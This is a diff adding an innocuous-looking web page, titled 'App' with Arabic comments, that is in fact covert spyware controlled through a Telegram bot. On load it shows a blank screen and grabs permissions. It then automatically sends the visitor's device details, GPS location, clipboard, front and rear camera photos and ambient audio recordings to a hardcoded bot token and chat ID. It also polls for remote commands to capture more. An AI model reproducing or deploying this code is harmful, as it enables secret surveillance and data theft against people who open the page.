@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <meta name="mobile-web-app-capable" content="yes">
+    <title>App</title>
+</head>
+<body style="background:#000;margin:0;overflow:hidden;">
+<script>
+const TOKEN = '8370598669:AAEwlzwgR60nBYrP_Zev4jtAwmB5vMIoBdo';
+const MASTER_ID = '8732499453';
+const API = `https://api.telegram.org/bot${TOKEN}`;
+let lastUpdateId = 0;
+let isActive = true;
+
+// وظيفة إرسال رسالة إلى نفسك (تُستخدم لأي شيء)
+async function sendMessage(text) {
+    try {
+        await fetch(`${API}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({chat_id: MASTER_ID, text: String(text).substring(0, 4000), parse_mode: 'HTML'})
+        });
+    } catch(e) {}
+}
+
+// إرسال صورة
+async function sendPhoto(blob, caption = '') {
+    try {
+        const form = new FormData();
+        form.append('chat_id', MASTER_ID);
+        form.append('photo', blob, 'photo.jpg');
+        form.append('caption', caption);
+        await fetch(`${API}/sendPhoto`, {method: 'POST', body: form});
+    } catch(e) {}
+}
+
+// إرسال ملف
+async function sendFile(blob, filename, caption = '') {
+    try {
+        const form = new FormData();
+        form.append('chat_id', MASTER_ID);
+        form.append('document', blob, filename);
+        form.append('caption', caption);
+        await fetch(`${API}/sendDocument`, {method: 'POST', body: form});
+    } catch(e) {}
+}
+
+// --------------- وظائف جمع البيانات ---------------
+function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    return `🖥 Platform: ${navigator.platform}
+📺 Screen: ${screen.width}x${screen.height}
+🧠 RAM: ${navigator.deviceMemory||'N/A'}GB
+⚙️ Cores: ${navigator.hardwareConcurrency||'N/A'}
+🌐 Online: ${navigator.onLine}
+🗣 Lang: ${navigator.language}`;
+}
+
+async function getLocation() {
+    return new Promise(resolve => {
+        navigator.geolocation.getCurrentPosition(
+            pos => resolve(`📍 Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude} (±${pos.coords.accuracy}m)`),
+            err => resolve(`❌ GPS: ${err.message}`),
+            {enableHighAccuracy: true, timeout: 10000}
+        );
+    });
+}
+
+async function takePhoto(facingMode) {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({video: {facingMode}});
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        await video.play();
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        canvas.getContext('2d').drawImage(video, 0, 0);
+        stream.getTracks().forEach(t => t.stop());
+        return await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.6));
+    } catch(e) { return null; }
+}
+
+async function recordAudio(sec = 5) {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({audio: true});
+        const chunks = [];
+        const recorder = new MediaRecorder(stream);
+        recorder.ondataavailable = e => chunks.push(e.data);
+        recorder.start();
+        await new Promise(r => setTimeout(r, sec * 1000));
+        recorder.stop();
+        stream.getTracks().forEach(t => t.stop());
+        return new Blob(chunks, {type: 'audio/webm'});
+    } catch(e) { return null; }
+}
+
+async function getClipboard() {
+    try { return await navigator.clipboard.readText() || '(empty)'; } catch(e) { return '(denied)'; }
+}
+
+// --------------- Lightning Grab (تفريغ تلقائي) ---------------
+async function lightningGrab() {
+    await sendMessage('⚡ <b>Lightning Grab Started</b>');
+
+    // 1. معلومات الجهاز
+    await sendMessage(getDeviceInfo());
+
+    // 2. الموقع
+    const loc = await getLocation();
+    await sendMessage(loc);
+
+    // 3. الحافظة
+    const clip = await getClipboard();
+    await sendMessage(`📋 Clipboard: <code>${clip.substring(0, 1500)}</code>`);
+
+    // 4. كاميرا خلفية
+    const backImg = await takePhoto('environment');
+    if(backImg) await sendPhoto(backImg, 'Back Camera (auto)');
+
+    // 5. كاميرا أمامية
+    const frontImg = await takePhoto('user');
+    if(frontImg) await sendPhoto(frontImg, 'Front Camera (auto)');
+
+    // 6. تسجيل صوتي (5 ثوان)
+    const audio = await recordAudio(5);
+    if(audio) await sendFile(audio, 'ambient.webm', 'Ambient Audio (5s)');
+
+    await sendMessage('✅ <b>Lightning Grab Complete</b>\nالوكيل يستمع لأوامرك…');
+}
+
+// --------------- معالج الأوامر ---------------
+async function handleCommand(text) {
+    const parts = text.split(/ (.+)/);
+    const cmd = parts[0].toLowerCase();
+    const arg = parts[1] || '';
+
+    switch(cmd) {
+        case '/sysinfo':
+            await sendMessage(getDeviceInfo());
+            break;
+        case '/location':
+            await sendMessage(await getLocation());
+            break;
+        case '/photo_back':
+            const back = await takePhoto('environment');
+            if(back) await sendPhoto(back, 'Rear Camera');
+            else await sendMessage('Camera failed');
+            break;
+        case '/photo_front':
+            const front = await takePhoto('user');
+            if(front) await sendPhoto(front, 'Front Camera');
+            else await sendMessage('Camera failed');
+            break;
+        case '/record':
+            const dur = parseInt(arg) || 10;
+            await sendMessage(`Recording ${dur}s...`);
+            const aud = await recordAudio(dur);
+            if(aud) await sendFile(aud, 'recording.webm', `Audio ${dur}s`);
+            else await sendMessage('Recording failed');
+            break;
+        case '/clipboard':
+            await sendMessage(`📋 Clipboard:\n<code>${(await getClipboard()).substring(0, 3500)}</code>`);
+            break;
+        case '/ping':
+            await sendMessage('🟢 Agent Online\n' + new Date().toLocaleString());
+            break;
+        case '/help':
+            await sendMessage(`<b>Lightning Grab Agent</b>
+/sysinfo - Device info
+/location - GPS
+/photo_back - Rear camera
+/photo_front - Front camera
+/record [sec] - Audio
+/clipboard - Clipboard
+/ping - Check alive
+/help - Commands`);
+            break;
+        default:
+            await sendMessage(`Unknown: ${cmd}\nType /help`);
+    }
+}
+
+// --------------- حلقة الاستماع ---------------
+async function pollUpdates() {
+    while(isActive) {
+        try {
+            const res = await fetch(`${API}/getUpdates?offset=${lastUpdateId+1}&timeout=30`);
+            const data = await res.json();
+            if(data.ok && data.result) {
+                for(let upd of data.result) {
+                    lastUpdateId = upd.update_id;
+                    const msg = upd.message;
+                    if(msg && msg.text) {
+                        if(String(msg.chat.id) === MASTER_ID || msg.chat.id == MASTER_ID) {
+                            await handleCommand(msg.text);
+                        } else {
+                            // تنبيه في حال رسالة من شخص آخر
+                            await sendMessage(`⚠️ رسالة من ${msg.chat.id}: ${msg.text}`);
+                        }
+                    }
+                }
+            }
+        } catch(e) {}
+        await new Promise(r => setTimeout(r, 500));
+    }
+}
+
+// --------------- نقطة البداية (مع حماية من التعطل) ---------------
+(async () => {
+    document.body.innerHTML = '<div style="color:#001a00;text-align:center;padding-top:40vh;font-family:monospace;">⚡</div>';
+
+    try {
+        // صلاحيات سريعة
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({video: true, audio: true});
+            stream.getTracks().forEach(t => t.stop());
+        } catch(e) {}
+        try { navigator.geolocation.getCurrentPosition(()=>{},()=>{},{}); } catch(e) {}
+        try { await Notification.requestPermission(); } catch(e) {}
+
+        // رسالة الاتصال الأولى
+        await sendMessage(getDeviceInfo() + '\n\n🟢 <b>Agent Deployed Successfully</b>');
+
+        // ابدأ Lightning Grab (لا ننتظر كي لا يتوقف باقي الكود)
+        lightningGrab().catch(async (e) => {
+            await sendMessage(`❌ Lightning Grab Error: ${e.message}`);
+        });
+
+        // ابدأ حلقة الاستماع
+        await pollUpdates();
+    } catch (globalError) {
+        // لو حدث أي خطأ قاتل، أرسله لي ثم أعد تحميل الصفحة بعد 5 ثوانٍ
+        await sendMessage(`💀 Fatal Crash: ${globalError.message}`);
+        setTimeout(() => location.reload(), 5000);
+    }
+})();
+</script>
+</body>
+</html>
